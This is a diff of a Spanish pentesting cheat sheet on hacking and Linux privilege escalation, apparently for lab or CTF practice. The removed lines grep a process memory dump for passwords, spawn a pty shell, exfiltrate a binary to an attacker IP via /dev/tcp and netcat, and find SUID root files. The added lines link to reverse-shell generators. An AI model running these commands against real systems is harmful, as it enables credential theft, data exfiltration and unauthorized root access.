@@ -101,26 +101,10 @@
 # 5. Hacking
 # 6. Escalado privilegios
 
-   ps -ef | grep "authenticator"
-   root      2027  2025  0 11:46 ?        00:00:00 authenticator
-   ./dump-memory.sh 2027  
-   strings *.dump | grep -i password
+ 
 
-  -  <a href="https://book.hacktricks.xyz/linux-hardening/privilege-escalation">Book hacktrick.xyz - Linux escalation</a>
-
-Cajón desastre ;)
-***
-Comandos útiles:
- - Shell python: python3 -c 'import pty;pty.spawn("/bin/bash")'
-
-- Transfencias de archivos con nc
-     Desde víctima:  $ cat /usr/bin/reset_root > /dev/tcp/192.168.56.101/9002<br>
-     Desde atacante: # nc -nlvp 9002 > reset_root
-- Ficheros con permisos de root: find / -type f -user root -perm /4000 2>/dev/null
-https://0xdf.gitlab.io/2022/05/31/setuid-rabbithole.html#testing-on-jail
-Recursos Linux Privilege Escalation <a href="https://book.hacktricks.xyz/linux-hardening/privilege-escalation">Linux escalation</a>
-
-- <a href="https://tex2e.github.io/reverse-shell-generator"></a>
+- <a href="https://tex2e.github.io/reverse-shell-generator">Reserver shell</a>
+- <a href="https://github.com/aitorseguramateos/Reverse-shell-generator">Reverse shell script</a>
 
 -  Detectar cifrado
   https://cyberchef.org/
